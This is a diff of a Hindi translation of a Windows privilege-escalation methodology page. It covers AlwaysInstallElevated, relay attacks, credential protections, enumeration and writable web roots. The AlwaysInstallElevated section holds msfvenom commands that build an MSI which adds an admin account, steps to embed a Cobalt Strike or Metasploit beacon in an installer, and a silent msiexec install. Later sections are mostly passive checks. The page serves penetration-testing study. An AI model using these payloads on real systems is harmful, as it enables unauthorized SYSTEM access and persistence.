+वास्तविक DC की [LDAP signing](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/ldap-signing) और [LDAPS channel-binding](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/ldap-channel-binding) नीतियाँ जाँचें, रिले की गई पहचान का ऑब्जेक्ट ACL, और चुनी गई COM क्लास के प्रमाणीकरण तथा प्रतिरूपण स्तर जाँचें। कॉलर का लॉगऑन प्रकार और क्रेडेंशियल संदर्भ मायने रखते हैं: WinRM सत्र का व्यवहार इंटरैक्टिव लॉगऑन या नए क्रेडेंशियल वाले लॉगऑन से अलग हो सकता है। फ़ायरवॉल/OXID रूटिंग और इंस्टॉल किए गए अपडेट भी नतीजा बदल सकते हैं। अनुमति देने वाली नीति या मेल खाती ACL को समीक्षा के लिए संभावित मामला मानें; निष्क्रिय गणना से COM कोएर्शन, रिले प्रमाणीकरण या डायरेक्टरी में लेखन शुरू नहीं होना चाहिए। मशीन-अकाउंट शैडो क्रेडेंशियल से मशीन टिकट मिल सकता है और, केवल तभी जब उस अकाउंट के पास आवश्यक डायरेक्टरी प्रतिकृति अधिकार हों, DCSync का अलग रास्ता खुल सकता है।
 
-[**https://github.com/Dec0ne/KrbRelayUp**](https://github.com/Dec0ne/KrbRelayUp) में **exploit खोजें**
+**एक्सप्लॉइट खोजें** [**https://github.com/Dec0ne/KrbRelayUp**](https://github.com/Dec0ne/KrbRelayUp)
 
-Attack के flow के बारे में अधिक जानकारी के लिए देखें [https://research.nccgroup.com/2019/08/20/kerberos-resource-based-constrained-delegation-when-an-image-change-leads-to-a-privilege-escalation/](https://research.nccgroup.com/2019/08/20/kerberos-resource-based-constrained-delegation-when-an-image-change-leads-to-a-privilege-escalation/)<sup>[[36]](#references)</sup>
+हमले के प्रवाह के बारे में अधिक जानकारी के लिए देखें [https://research.nccgroup.com/2019/08/20/kerberos-resource-based-constrained-delegation-when-an-image-change-leads-to-a-privilege-escalation/](https://research.nccgroup.com/2019/08/20/kerberos-resource-based-constrained-delegation-when-an-image-change-leads-to-a-privilege-escalation/)<sup>[[36]](#references)</sup>
 
 ## AlwaysInstallElevated
 
-**यदि** ये 2 registry keys **enabled** हों (value **0x1** हो), तो किसी भी privilege वाले users `*.msi` files को NT AUTHORITY\\**SYSTEM** के रूप में **install** (execute) कर सकते हैं।
+**यदि** ये 2 रजिस्टर **सक्षम** हैं (मान **0x1** है), तो किसी भी विशेषाधिकार वाले उपयोगकर्ता **इंस्टॉल** कर सकते हैं (निष्पादित) `*.msi` फ़ाइलों को NT AUTHORITY\\**SYSTEM** के रूप में।
 
 ```bash
 reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 ```
 
-### Metasploit payloads
+### <span class="translation-source-anchor" id="metasploit-payloads"></span>Metasploit पेलोड
 
 ```bash
 msfvenom -p windows/adduser USER=rottenadmin PASS=P@ssword123! -f msi-nouac -o alwe.msi #No uac format
 msfvenom -p windows/adduser USER=rottenadmin PASS=P@ssword123! -f msi -o alwe.msi #Using the msiexec the uac won't be prompted
 ```
 
-यदि आपके पास meterpreter session है, तो आप इस technique को **`exploit/windows/local/always_install_elevated`** module का उपयोग करके automate कर सकते हैं।
+यदि आपके पास meterpreter सत्र है, तो आप **`exploit/windows/local/always_install_elevated`** मॉड्यूल का उपयोग करके इस तकनीक को स्वचालित कर सकते हैं।
 
 ### PowerUP
 
-वर्तमान directory में privileges escalate करने के लिए Windows MSI binary बनाने हेतु PowerUP का `Write-UserAddMSI` command इस्तेमाल करें। यह script एक precompiled MSI installer बनाती है, जो user/group जोड़ने के लिए prompt करता है (इसलिए आपको GIU access की आवश्यकता होगी):
+विशेषाधिकार बढ़ाने के लिए मौजूदा डायरेक्टरी में Windows MSI बाइनरी बनाने हेतु power-up का `Write-UserAddMSI` कमांड इस्तेमाल करें। यह स्क्रिप्ट पहले से संकलित MSI इंस्टॉलर बनाती है, जो उपयोगकर्ता/समूह जोड़ने का संकेत देता है (इसलिए आपको GIU एक्सेस की आवश्यकता होगी):
 
 ```
 Write-UserAddMSI
 ```
 
-Just बनाए गए binary को privileges escalate करने के लिए execute करें।
+विशेषाधिकार बढ़ाने के लिए बनाई गई बाइनरी को निष्पादित करें।
 
 ### MSI Wrapper
 
-इस tool का उपयोग करके MSI wrapper बनाने का तरीका जानने के लिए यह tutorial पढ़ें। ध्यान दें कि अगर आप **सिर्फ** **command lines** **execute** करना चाहते हैं, तो आप "**.bat**" file को wrap कर सकते हैं।
+इस ट्यूटोरियल को पढ़ें और जानें कि इस टूल का उपयोग करके MSI रैपर कैसे बनाया जाता है। ध्यान दें कि यदि आप "**.bat**" फ़ाइल को रैपर में शामिल कर सकते हैं, अगर आप **सिर्फ़** **चलाना** चाहते हैं **कमांड लाइनें**
+
 
 {{#ref}}
 msi-wrapper.md
 {{#endref}}
 
-### Create MSI with WIX
+### <span class="translation-source-anchor" id="create-msi-with-wix"></span>WIX से MSI बनाएँ
 
 
 {{#ref}}
 create-msi-with-wix.md
 {{#endref}}
 
-### Create MSI with Visual Studio
+### <span class="translation-source-anchor" id="create-msi-with-visual-studio"></span>Visual Studio से MSI बनाएँ
 
-- Cobalt Strike या Metasploit से `C:\privesc\beacon.exe` में एक **नया Windows EXE TCP payload** **Generate** करें।
-- **Visual Studio** खोलें, **Create a new project** चुनें और search box में "installer" टाइप करें। **Setup Wizard** project चुनें और **Next** पर क्लिक करें।
-- Project को कोई नाम दें, जैसे **AlwaysPrivesc**; location के लिए **`C:\privesc`** इस्तेमाल करें; **place solution and project in the same directory** चुनें और **Create** पर क्लिक करें।
-- **Next** पर क्लिक करते रहें, जब तक आप step 3 of 4 (शामिल करने के लिए files चुनें) पर न पहुँच जाएँ। **Add** पर क्लिक करें और अभी-अभी बनाया गया Beacon payload चुनें। फिर **Finish** पर क्लिक करें।
-- **Solution Explorer** में **AlwaysPrivesc** project को चुनें और **Properties** में **TargetPlatform** को **x86** से **x64** में बदलें।
-  - आप अन्य properties भी बदल सकते हैं, जैसे **Author** और **Manufacturer**, जिससे installed app अधिक वैध दिख सकता है।
-- Project पर right-click करें और **View > Custom Actions** चुनें।
-- **Install** पर right-click करें और **Add Custom Action** चुनें।
-- **Application Folder** पर double-click करें, अपनी **beacon.exe** file चुनें और **OK** पर क्लिक करें। इससे सुनिश्चित होगा कि installer चलाते ही beacon payload execute हो जाए।
-- **Custom Action Properties** के अंतर्गत, **Run64Bit** को **True** में बदलें।
-- अंत में, **build it**।
-  - अगर चेतावनी `File 'beacon-tcp.exe' targeting 'x64' is not compatible with the project's target platform 'x86'` दिखाई दे, तो सुनिश्चित करें कि आपने platform को x64 पर सेट किया है।
+- Cobalt Strike या Metasploit से `C:\privesc\beacon.exe` में **एक नया Windows EXE TCP पेलोड** **जनरेट** करें
+- **Visual Studio** खोलें, **नया प्रोजेक्ट बनाएँ** चुनें और खोज बॉक्स में "installer" टाइप करें। **Setup Wizard** प्रोजेक्ट चुनें और **Next** पर क्लिक करें।
+- प्रोजेक्ट का नाम, जैसे **AlwaysPrivesc**, दें; स्थान के लिए **`C:\privesc`** इस्तेमाल करें; **समाधान और प्रोजेक्ट को एक ही डायरेक्टरी में रखें** चुनें और **Create** पर क्लिक करें।
+- चरण 4 में से 3 (शामिल करने के लिए फ़ाइलें चुनें) तक पहुँचने तक **Next** पर क्लिक करते रहें। **Add** पर क्लिक करें और अभी जनरेट किया गया Beacon पेलोड चुनें। फिर **Finish** पर क्लिक करें।
+- **Solution Explorer** में **AlwaysPrivesc** प्रोजेक्ट को हाइलाइट करें और **Properties** में, **TargetPlatform** को **x86** से बदलकर **x64** करें।
+  - ऐसी अन्य प्रॉपर्टीज़ भी हैं जिन्हें आप बदल सकते हैं, जैसे **लेखक** और **निर्माता** , जिससे इंस्टॉल किया गया ऐप अधिक वैध दिख सकता है।
+- प्रोजेक्ट पर राइट-क्लिक करें और **देखें > कस्टम ऐक्शन्स** चुनें।
+- **इंस्टॉल** पर राइट-क्लिक करें और **कस्टम ऐक्शन जोड़ें** चुनें।
+- **एप्लिकेशन फ़ोल्डर** पर डबल-क्लिक करें, अपनी **beacon.exe** फ़ाइल चुनें और **ठीक है** पर क्लिक करें। इससे यह सुनिश्चित होगा कि इंस्टॉलर चलाते ही beacon पेलोड निष्पादित हो जाए।
+- **कस्टम ऐक्शन प्रॉपर्टीज़** के अंतर्गत, **Run64Bit** को **True** में बदलें।
+- अंत में, **इसे बिल्ड करें**।
+  - यदि चेतावनी `File 'beacon-tcp.exe' targeting 'x64' is not compatible with the project's target platform 'x86'` दिखाई देती है, तो सुनिश्चित करें कि आपने प्लेटफ़ॉर्म x64 पर सेट किया है।
 
-### MSI Installation
+### <span class="translation-source-anchor" id="msi-installation"></span>MSI इंस्टॉलेशन
 
-malicious `.msi` file को **background** में **install** करने के लिए:
+दुर्भावनापूर्ण `.msi` फ़ाइल का **इंस्टॉलेशन** **पृष्ठभूमि में:** निष्पादित करने के लिए
 
 ```
 msiexec /quiet /qn /i C:\Users\Steve.INFERNO\Downloads\alwe.msi
 ```
 
-To exploit इस vulnerability का, आप इसका उपयोग कर सकते हैं: _exploit/windows/local/always_install_elevated_
+इस भेद्यता का फायदा उठाने के लिए आप यह इस्तेमाल कर सकते हैं: _exploit/windows/local/always_install_elevated_
 
-## Antivirus और Detectors
+## <span class="translation-source-anchor" id="antivirus-and-detectors"></span>एंटीवायरस और डिटेक्टर
 
-### ऑडिट सेटिंग्स
+### <span class="translation-source-anchor" id="audit-settings"></span>ऑडिट सेटिंग्स
 
 ये सेटिंग्स तय करती हैं कि क्या **लॉग** किया जा रहा है, इसलिए आपको इन पर ध्यान देना चाहिए
 
@@ -493,7 +494,7 @@ reg query HKLM\Software\Microsoft\Windows\CurrentVersion\Policies\System\Audit
 
 ### WEF
 
-Windows Event Forwarding में यह जानना दिलचस्प है कि logs कहाँ भेजे जाते हैं
+Windows Event Forwarding के बारे में यह जानना उपयोगी है कि लॉग कहाँ भेजे जाते हैं
 
 ```bash
 reg query HKLM\Software\Policies\Microsoft\Windows\EventLog\EventForwarding\SubscriptionManager
@@ -501,7 +502,7 @@ reg query HKLM\Software\Policies\Microsoft\Windows\EventLog\EventForwarding\Subs
 
 ### LAPS
 
-**LAPS** को domain से जुड़े कंप्यूटरों पर **स्थानीय Administrator passwords के प्रबंधन** के लिए डिज़ाइन किया गया है। यह सुनिश्चित करता है कि हर password **अद्वितीय, randomised और नियमित रूप से अपडेट** किया जाए। ये passwords Active Directory में सुरक्षित रूप से संग्रहीत होते हैं और इन्हें केवल वे उपयोगकर्ता ही एक्सेस कर सकते हैं जिन्हें ACLs के माध्यम से पर्याप्त permissions दी गई हों। इससे वे अधिकृत होने पर स्थानीय admin passwords देख सकते हैं।
+**LAPS** को **स्थानीय Administrator पासवर्ड के प्रबंधन** के लिए डिज़ाइन किया गया है, ताकि डोमेन से जुड़े कंप्यूटरों पर हर पासवर्ड **अद्वितीय, यादृच्छिक और नियमित रूप से अपडेट किया गया** हो। ये पासवर्ड Active Directory में सुरक्षित रूप से संग्रहीत होते हैं और केवल वे उपयोगकर्ता ही इन्हें ऐक्सेस कर सकते हैं जिन्हें ACL के माध्यम से पर्याप्त अनुमतियाँ दी गई हों। इससे वे अधिकृत होने पर स्थानीय एडमिन पासवर्ड देख सकते हैं।
 
 
 {{#ref}}
@@ -510,44 +511,44 @@ reg query HKLM\Software\Policies\Microsoft\Windows\EventLog\EventForwarding\Subs
 
 ### WDigest
 
-सक्रिय होने पर, **plain-text passwords LSASS** (Local Security Authority Subsystem Service) में संग्रहीत होते हैं।\
-[**इस पेज पर WDigest के बारे में अधिक जानकारी**](../stealing-credentials/credentials-protections.md#wdigest).
+यदि सक्रिय हो, तो **साधारण-पाठ वाले पासवर्ड LSASS** (Local Security Authority Subsystem Service) में संग्रहीत होते हैं।\
+[**इस पृष्ठ पर WDigest के बारे में अधिक जानकारी**](../stealing-credentials/credentials-protections.md#wdigest)।
 
 ```bash
 reg query 'HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest' /v UseLogonCredential
 ```
 
-### LSA Protection
+### <span class="translation-source-anchor" id="lsa-protection"></span>LSA सुरक्षा
 
-**Windows 8.1** से, Microsoft ने Local Security Authority (LSA) के लिए बेहतर सुरक्षा शुरू की, ताकि अविश्वसनीय प्रक्रियाओं द्वारा इसकी **memory पढ़ने** या code inject करने के प्रयासों को **रोका** जा सके और सिस्टम को अधिक सुरक्षित बनाया जा सके।\
-[**LSA Protection के बारे में अधिक जानकारी यहाँ**](../stealing-credentials/credentials-protections.md#lsa-protection).
+**Windows 8.1** से शुरू करके, Microsoft ने Local Security Authority (LSA) के लिए बेहतर सुरक्षा पेश की, ताकि अविश्वसनीय प्रक्रियाओं द्वारा इसकी **मेमोरी पढ़ने** या कोड इंजेक्ट करने के प्रयासों को **रोका** जा सके और सिस्टम को अधिक सुरक्षित बनाया जा सके।\
+[**यहाँ LSA Protection के बारे में अधिक जानकारी**](../stealing-credentials/credentials-protections.md#lsa-protection)।
 
 ```bash
 reg query 'HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\LSA' /v RunAsPPL
 ```
 
-### Credentials Guard
+### <span class="translation-source-anchor" id="credentials-guard"></span>क्रेडेंशियल्स गार्ड
 
-**Credential Guard** को **Windows 10** में पेश किया गया था। इसका उद्देश्य डिवाइस पर संग्रहीत credentials को pass-the-hash attacks जैसे खतरों से सुरक्षित रखना है। [**Credential Guard के बारे में अधिक जानकारी यहाँ उपलब्ध है।**](../stealing-credentials/credentials-protections.md#credential-guard)
+**Credential Guard** को **Windows 10** में पेश किया गया था। इसका उद्देश्य किसी डिवाइस पर संग्रहीत क्रेडेंशियल्स को पास-द-हैश हमलों जैसे खतरों से सुरक्षित रखना है। [**Credential Guard के बारे में अधिक जानकारी यहाँ उपलब्ध है।**](../stealing-credentials/credentials-protections.md#credential-guard)
 
 ```bash
 reg query 'HKLM\System\CurrentControlSet\Control\LSA' /v LsaCfgFlags
 ```
 
-### Cached Credentials
+### <span class="translation-source-anchor" id="cached-credentials"></span>कैश किए गए क्रेडेंशियल्स
 
-**Domain credentials** को **Local Security Authority** (LSA) द्वारा authenticate किया जाता है और operating system के components इनका उपयोग करते हैं। जब किसी user का logon data किसी registered security package द्वारा authenticate किया जाता है, तो आमतौर पर उस user के लिए domain credentials स्थापित हो जाते हैं।\
-[**Cached Credentials के बारे में अधिक जानकारी यहाँ**](../stealing-credentials/credentials-protections.md#cached-credentials).
+**डोमेन क्रेडेंशियल्स** का प्रमाणीकरण **Local Security Authority** (LSA) द्वारा किया जाता है और ऑपरेटिंग सिस्टम के घटक उनका उपयोग करते हैं। जब किसी उपयोगकर्ता के लॉगऑन डेटा का प्रमाणीकरण किसी पंजीकृत सुरक्षा पैकेज द्वारा किया जाता है, तो आम तौर पर उस उपयोगकर्ता के लिए डोमेन क्रेडेंशियल्स स्थापित किए जाते हैं।\
+[**कैश किए गए क्रेडेंशियल्स के बारे में अधिक जानकारी यहाँ**](../stealing-credentials/credentials-protections.md#cached-credentials)।
 
 ```bash
 reg query "HKEY_LOCAL_MACHINE\SOFTWARE\MICROSOFT\WINDOWS NT\CURRENTVERSION\WINLOGON" /v CACHEDLOGONSCOUNT
 ```
 
-## उपयोगकर्ता और समूह
+## <span class="translation-source-anchor" id="users--groups"></span>उपयोगकर्ता और समूह
 
-### उपयोगकर्ताओं और समूहों की सूची बनाएँ
+### <span class="translation-source-anchor" id="enumerate-users--groups"></span>उपयोगकर्ताओं और समूहों की सूची बनाएँ
 
-आपको जाँचना चाहिए कि जिन समूहों के आप सदस्य हैं, उनमें से किसी के पास दिलचस्प अनुमतियाँ हैं या नहीं।
+जाँचें कि जिन समूहों के आप सदस्य हैं, उनमें से किसी के पास उपयोगी अनुमतियाँ तो नहीं हैं
 
 ```bash
 # CMD
@@ -564,57 +565,57 @@ Get-ChildItem C:\Users -Force | select Name
 Get-LocalGroupMember Administrators | ft Name, PrincipalSource
 ```
 
-### Privileged groups
+### <span class="translation-source-anchor" id="privileged-groups"></span>विशेषाधिकार प्राप्त समूह
 
-अगर आप **किसी privileged group के सदस्य हैं, तो आप privileges escalate कर सकते हैं**। privileged groups और privileges escalate करने के लिए उनका दुरुपयोग करने के तरीके यहाँ जानें:
+यदि आप **किसी विशेषाधिकार प्राप्त समूह के सदस्य हैं, तो आप विशेषाधिकार बढ़ा सकते हैं**। विशेषाधिकार प्राप्त समूहों और विशेषाधिकार बढ़ाने के लिए उनका दुरुपयोग करने के तरीकों के बारे में यहाँ जानें:
 
 
 {{#ref}}
 ../active-directory-methodology/privileged-groups-and-token-privileges.md
 {{#endref}}
 
-### Token manipulation
+### <span class="translation-source-anchor" id="token-manipulation"></span>टोकन में हेरफेर
 
-इस पेज पर **token** के बारे में **और जानें**: [**Windows Tokens**](../authentication-credentials-uac-and-efs/index.html#access-tokens)।\
-**दिलचस्प tokens** के बारे में जानने और उनका दुरुपयोग करने के तरीके जानने के लिए यह पेज देखें:
+**और जानें** कि इस पेज पर **टोकन** क्या है: [**Windows Tokens**](../authentication-credentials-uac-and-efs/index.html#access-tokens)।\
+**रोचक टोकनों के बारे में जानने** और उनका दुरुपयोग कैसे किया जाता है, यह जानने के लिए यह पृष्ठ देखें:
 
 
 {{#ref}}
 privilege-escalation-abusing-tokens.md
 {{#endref}}
 
-### Logged users / Sessions
+### <span class="translation-source-anchor" id="logged-users--sessions"></span>लॉग इन किए हुए उपयोगकर्ता / सत्र
 
 ```bash
 qwinsta
 klist sessions
 ```
 
-### होम फ़ोल्डरें
+### <span class="translation-source-anchor" id="home-folders"></span>होम फ़ोल्डर
 
 ```bash
 dir C:\Users
 Get-ChildItem C:\Users
 ```
 
-### पासवर्ड नीति
+### <span class="translation-source-anchor" id="password-policy"></span>पासवर्ड नीति
 
 ```bash
 net accounts
 ```
 
-### क्लिपबोर्ड की सामग्री प्राप्त करें
+### <span class="translation-source-anchor" id="get-the-content-of-the-clipboard"></span>क्लिपबोर्ड की सामग्री प्राप्त करें
 
 ```bash
 powershell -command "Get-Clipboard"
 ```
 
-## चल रही Processes
+## <span class="translation-source-anchor" id="running-processes"></span>चल रही प्रक्रियाएँ
 
-### File और Folder Permissions
+### <span class="translation-source-anchor" id="file-and-folder-permissions"></span>फ़ाइल और फ़ोल्डर की अनुमतियाँ
 
-सबसे पहले, processes की सूची बनाते समय **process की command line में passwords जांचें**।\
-जांचें कि क्या आप **चल रहे किसी binary को overwrite** कर सकते हैं या संभावित [**DLL Hijacking attacks**](dll-hijacking/index.html) का फायदा उठाने के लिए binary folder पर आपके पास write permissions हैं:
+सबसे पहले, प्रक्रियाओं की सूची बनाते समय **प्रक्रिया की कमांड लाइन में पासवर्ड खोजें**।\
+जाँचें कि क्या आप **चल रही किसी बाइनरी को ओवरराइट कर सकते हैं** , या क्या आपको बाइनरी फ़ोल्डर में लिखने की अनुमति है, ताकि संभावित [**DLL Hijacking हमलों**](dll-hijacking/index.html) का लाभ उठाया जा सके:
 
 ```bash
 Tasklist /SVC #List processes running and services
@@ -627,11 +628,11 @@ Get-WmiObject -Query "Select * from Win32_Process" | where {$_.Name -notlike "sv
 Get-Process | where {$_.ProcessName -notlike "svchost*"} | ft ProcessName, Id
 ```
 
-हमेशा चल रहे [**electron/cef/chromium debuggers** की जाँच करें, आप privileges escalate करने के लिए उनका दुरुपयोग कर सकते हैं](../../linux-hardening/software-information/electron-cef-chromium-debugger-abuse.md).
+हमेशा जाँचें कि कोई [**electron/cef/chromium डिबगर** चल तो नहीं रहा; विशेषाधिकार बढ़ाने के लिए आप उसका दुरुपयोग कर सकते हैं](../../linux-hardening/software-information/electron-cef-chromium-debugger-abuse.md)।
 
-Debugger listener थोड़े समय के लिए चल सकता है, इसलिए एक passive port snapshot में उसका न दिखना यह साबित नहीं करता कि वह कभी expose नहीं हुआ था। दिखे हुए किसी भी listener का PID, process owner और उस तक पहुँचने की कम privileges वाले user की क्षमता से मिलान करें; केवल application name या debug flag से cross-user code execution साबित नहीं होता। नियमित enumeration को passive रखें और debugger commands न भेजें।
+डिबगर का लिसनर थोड़े समय के लिए सक्रिय हो सकता है, इसलिए पोर्ट की किसी एक निष्क्रिय स्नैपशॉट में उसका न दिखना यह साबित नहीं करता कि वह कभी उजागर नहीं हुआ। देखे गए किसी भी लिसनर का उसके PID, प्रक्रिया के स्वामी और उस तक पहुँचने की कम विशेषाधिकार वाले उपयोगकर्ता की क्षमता से मिलान करें; केवल एप्लिकेशन का नाम या डिबग फ़्लैग यह साबित नहीं करता कि उपयोगकर्ताओं के बीच कोड निष्पादन संभव है। नियमित गणना निष्क्रिय तरीके से करें, डीबगर कमांड न भेजें।
 
-**Processes की binaries की permissions जाँचना**
+**प्रक्रियाओं की बाइनरी फ़ाइलों की अनुमतियाँ जाँचना**
 
 ```bash
 for /f "tokens=2 delims='='" %%x in ('wmic process list full^|find /i "executablepath"^|find /i /v "system32"^|find ":"') do (
@@ -642,7 +643,7 @@ for /f "tokens=2 delims='='" %%x in ('wmic process list full^|find /i "executabl
 )
 ```
 
-**प्रोसेस बाइनरीज़ के फ़ोल्डरों की अनुमतियों की जाँच (**[**DLL Hijacking**](dll-hijacking/index.html)**)**
+**प्रक्रियाओं की बाइनरी फ़ाइलों वाले फ़ोल्डरों की अनुमतियाँ जाँचना (**[**DLL हाइजैकिंग**](dll-hijacking/index.html)**)**
 
 ```bash
 for /f "tokens=2 delims='='" %%x in ('wmic process list full^|find /i "executablepath"^|find /i /v
@@ -652,13 +653,13 @@ todos %username%" && echo.
 )
 ```
 
-### Snort dynamic preprocessor directories
+### <span class="translation-source-anchor" id="snort-dynamic-preprocessor-directories"></span>Snort डायनेमिक प्रीप्रोसेसर निर्देशिकाएँ
 
-Snort 2, कॉन्फ़िगरेशन में घोषित `dynamicpreprocessor directory` से shared libraries लोड कर सकता है, जिसे `snort.exe -c <config>` से चुना जाता है। किसी scheduled task या service के लिए, जो Snort को किसी अलग account के तहत चलाती है, उसी कॉन्फ़िगरेशन और घोषित module directory की ACL की जाँच करें। यदि आपका token वहाँ files बना सकता है, तो अगली बार task या service द्वारा modules लोड किए जाने पर उस path की code execution के लिए समीक्षा की जा सकती है। run-as account के प्रभावी privileges, सक्रिय कॉन्फ़िगरेशन, module compatibility और किसी भी deny या share restriction की पुष्टि करें; केवल writable directory से privilege escalation सिद्ध नहीं होता। [Snort's dynamic-preprocessor documentation](https://www.snort.org/documents/dpx-readme) runtime module loading का वर्णन करता है।
+Snort 2, `dynamicpreprocessor directory` में से साझा लाइब्रेरी लोड कर सकता है, जिसे `snort.exe -c <config>` से चुने गए कॉन्फ़िगरेशन में घोषित किया गया हो। किसी शेड्यूल किए गए कार्य या सेवा के लिए, जो Snort को किसी दूसरे खाते के अंतर्गत चलाती है, उस सटीक कॉन्फ़िगरेशन और घोषित मॉड्यूल निर्देशिका की ACL जाँचें। यदि आपका टोकन वहाँ फ़ाइलें बना सकता है, तो अगली बार उस कार्य या सेवा द्वारा मॉड्यूल लोड किए जाने पर कोड निष्पादन की समीक्षा के लिए यह पथ उम्मीदवार है। रन-ऐज़ खाते के प्रभावी विशेषाधिकारों, सक्रिय कॉन्फ़िगरेशन, मॉड्यूल अनुकूलता और किसी भी डिनाय या शेयर प्रतिबंध की पुष्टि करें; केवल लिखने योग्य निर्देशिका होने से विशेषाधिकार वृद्धि साबित नहीं होती। [Snort के डायनेमिक प्रीप्रोसेसर का दस्तावेज़](https://www.snort.org/documents/dpx-readme) रनटाइम मॉड्यूल लोडिंग का वर्णन करता है।
 
-### writable document root वाली privileged web service
+### <span class="translation-source-anchor" id="privileged-web-service-with-a-writable-document-root"></span>लिखने योग्य दस्तावेज़ रूट वाली विशेषाधिकार-प्राप्त वेब सेवा
 
-Windows Apache installation पर, service के executable path और run-as account की तुलना उसके सक्रिय `httpd.conf` में दिए `DocumentRoot` से करें। सामान्य XAMPP layout के लिए, `C:\xampp\apache\conf\httpd.conf` और उसके configured document root की ACL जाँचें, जो अक्सर `C:\xampp\htdocs` होता है। यदि Apache `LocalSystem` के रूप में चलता है और कम privileges वाला user उस root में files बना सकता है, तो server-side code execution host privilege boundary पार कर सकता है। पुष्टि करें कि service चल रही है, वही सटीक path serve किया जा रहा है, और server-side handler उस file type को process करता है; केवल writable root से सिर्फ file creation सिद्ध होती है। कोई probe लिखे बिना ACL जाँचें:
+Windows Apache इंस्टॉलेशन पर, सेवा के निष्पादन पथ और रन-ऐज़ खाते की तुलना उसके सक्रिय `httpd.conf` में दिए गए `DocumentRoot` से करें। सामान्य XAMPP लेआउट के लिए, `C:\xampp\apache\conf\httpd.conf` और उसके कॉन्फ़िगर किए गए दस्तावेज़ रूट की ACL जाँचें, जो अक्सर `C:\xampp\htdocs` होता है। यदि कम विशेषाधिकार वाला उपयोगकर्ता उस रूट में फ़ाइलें बना सकता है, जबकि Apache `LocalSystem` के रूप में चलता है, तो सर्वर-साइड कोड निष्पादन होस्ट की विशेषाधिकार सीमा पार कर सकता है। पुष्टि करें कि सेवा चल रही है, सटीक पथ सर्व किया जा रहा है और सर्वर-साइड हैंडलर फ़ाइल प्रकार को संसाधित करता है; केवल लिखने योग्य रूट फ़ाइल बनाने की क्षमता साबित करता है। कोई जाँच-फ़ाइल लिखे बिना ACL देखें:
 
 ```powershell
 Get-CimInstance Win32_Service -Filter "Name='Apache2.4'" | Select-Object Name, State, StartName, PathName
@@ -666,68 +667,68 @@ Select-String -Path 'C:\xampp\apache\conf\httpd.conf' -Pattern '^\s*DocumentRoot
 icacls 'C:\xampp\htdocs'
 ```
 
-For a conventional WAMP installation, service किसी versioned `C:\wamp64\bin\apache\apache*\bin\httpd.exe` (या 32-bit layout के लिए `C:\wamp\...`) की ओर point कर सकती है। इसकी configuration पास में `conf\httpd.conf` के अंतर्गत और default root `C:\wamp64\www` या `C:\wamp\www` हो सकता है। Exact service image, उसका run-as identity, effective `DocumentRoot` (जिसमें `${INSTALL_DIR}` का expansion और virtual-host overrides शामिल हैं), और root ACL को एक साथ जाँचें। WAMP directory का writable होना यह साबित नहीं करता कि Apache `SYSTEM` के रूप में चलता है या submit की गई file को execute करता है। [Apache बताता है कि Windows service अपनी configuration कैसे चुनती है](https://httpd.apache.org/docs/2.4/platform/windows.html#winnt-service).
+सामान्य WAMP इंस्टॉलेशन में, सेवा किसी संस्करण-युक्त `C:\wamp64\bin\apache\apache*\bin\httpd.exe` (या 32-बिट लेआउट के लिए `C:\wamp\...`) की ओर संकेत कर सकती है; कॉन्फ़िगरेशन उसके पास `conf\httpd.conf` में और डिफ़ॉल्ट रूट `C:\wamp64\www` या `C:\wamp\www` में हो सकता है। सटीक सेवा इमेज, उसकी रन-ऐज़ पहचान, प्रभावी `DocumentRoot` (जिसमें `${INSTALL_DIR}` का विस्तार और वर्चुअल-होस्ट ओवरराइड शामिल हैं) तथा रूट ACL—इन सभी की एक साथ जाँच करें। लिखने योग्य WAMP निर्देशिका से यह साबित नहीं होता कि Apache `SYSTEM` के रूप में चलता है या सबमिट की गई फ़ाइल निष्पादित करता है। [Apache बताता है कि Windows सेवा अपना कॉन्फ़िगरेशन कैसे चुनती है](https://httpd.apache.org/docs/2.4/platform/windows.html#winnt-service)।
 
-### Writable IIS root और application-pool network identity
+### <span class="translation-source-anchor" id="writable-iis-root-and-application-pool-network-identity"></span>लिखने योग्य IIS रूट और एप्लिकेशन पूल की नेटवर्क पहचान
 
-IIS के लिए, `applicationHost.config` में किसी writable physical directory को **active site/application** से map करें, फिर उसका configured pool और server-side handler पहचानें। Served directory में रखा code तभी pool के रूप में चलता है जब IIS उस file type को process करे और उस route तक पहुँचना संभव हो। Writable directory को code execution मानने से पहले current user की effective create-file access, site runtime state, handler और per-path overrides जाँचें।
+IIS में, किसी लिखने योग्य भौतिक निर्देशिका को `applicationHost.config` में किसी **सक्रिय साइट/एप्लिकेशन** से मैप करें, फिर उसके कॉन्फ़िगर किए गए पूल और सर्वर-साइड हैंडलर की पहचान करें। सर्व की गई निर्देशिका में रखे गए कोड कोड-पूल के रूप में तभी चलता है, जब IIS उस फ़ाइल प्रकार को संसाधित करे और उस मार्ग तक पहुँचा जा सके। लिखने योग्य निर्देशिका को कोड निष्पादन मानने से पहले, मौजूदा उपयोगकर्ता की प्रभावी फ़ाइल-बनाने की पहुँच, साइट की रनटाइम स्थिति, हैंडलर और प्रति-पथ ओवरराइड जाँचें।
 
-ASP.NET dynamic compilation की जाँच के लिए एक अलग path है: application की compilation directory के अंतर्गत generated files। Default रूप से यह संबंधित .NET Framework installation के नीचे `Temporary ASP.NET Files` directory होती है, लेकिन application का `<compilation tempDirectory>` इसे बदल सकता है। [Microsoft location और per-application subdirectories का दस्तावेज़ देता है](https://learn.microsoft.com/en-us/previous-versions/aspnet/ms366723%28v%3Dvs.100%29) और [ऐसे compilation directories को अलग रखने की सलाह देता है, जब application pools एक-दूसरे पर भरोसा नहीं करते](https://learn.microsoft.com/en-us/iis/manage/creating-websites/provisioning-iis-7-sites-for-shared-hosting#configuring-aspnet-temporary-compilation-directories)। यदि lower-privileged token किसी **विशिष्ट** application के cache में generated source बदल सकता है, तो पता करें कि क्या वह application इसे अधिक privileged [worker-process identity](https://learn.microsoft.com/en-us/iis/manage/configuring-security/application-pool-identities) के अंतर्गत दोबारा compile करती है। केवल file या directory ACL से code execution साबित नहीं होता: cache को active application, effective token और ACL, compilation settings, process identity और किसी भी recompile के timing से मिलाकर जाँचें। Read-only metadata review करें; enumeration के दौरान compilation trigger न करें या cache files न बदलें।
